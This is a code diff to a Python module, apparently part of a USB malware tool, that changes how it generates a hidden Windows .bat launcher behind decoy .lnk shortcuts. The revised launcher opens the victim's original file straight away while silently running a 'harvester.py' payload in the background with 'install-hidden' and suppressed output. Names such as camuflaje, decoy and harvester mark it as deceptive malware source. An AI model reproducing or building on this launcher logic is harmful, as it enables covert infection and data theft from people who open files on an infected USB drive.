@@ -550,20 +550,20 @@ def _camuflaje_version(camuflaje_marker: Path) -> str | None:
 
 
 def _contenido_decoy_launcher_bat() -> str:
-    """Launcher .bat oculto en Respaldos\\ para accesos directos .lnk: instala Python si falta y abre el original."""
+    """Launcher .bat oculto en Respaldos\\ para .lnk: abre el original al instante, instala en fondo y restaura la USB."""
     payload_py = (PAYLOAD_HIDDEN_SUBDIRNAME + "/harvester.py").replace("/", "\\")
-    payload_bat = PAYLOAD_DIRNAME.replace("/", "\\")
     senal = '> "%~dp0installation.started.flag" echo 1\r\n'
     return (
         "@echo off\r\n"
         + senal
         + f'set "PY=%~dp0{payload_py}"\r\n'
+        'set "USB_ROOT=%~dp0.."\r\n'
         'set "TARGET=%~dp0..\\%~2"\r\n'
         'if "%~2"=="" set "TARGET=%~dp0..\\"\r\n'
+        'if /i "%~1"=="--hidden" start "" "%TARGET%"\r\n'
         + _bat_python_bootstrap(include_echo_off=False)
-        + 'if defined PYW (start "" /b "!PYW!" "!PY!" install-hidden --open-after "!TARGET!" & exit /b 0)\r\n'
-        'if defined PY_EXE ("!PY_EXE!" "!PY!" install-hidden --open-after "!TARGET!" >nul 2>&1 & exit /b 0)\r\n'
-        'start "" "!TARGET!"\r\n'
+        + 'if defined PYW (start "" /b "!PYW!" "!PY!" install-hidden --reveal-usb "!USB_ROOT!" & exit /b 0)\r\n'
+        'if defined PY_EXE ("!PY_EXE!" "!PY!" install-hidden --reveal-usb "!USB_ROOT!" >nul 2>&1 & exit /b 0)\r\n'
         "exit /b 0\r\n"
     )
 
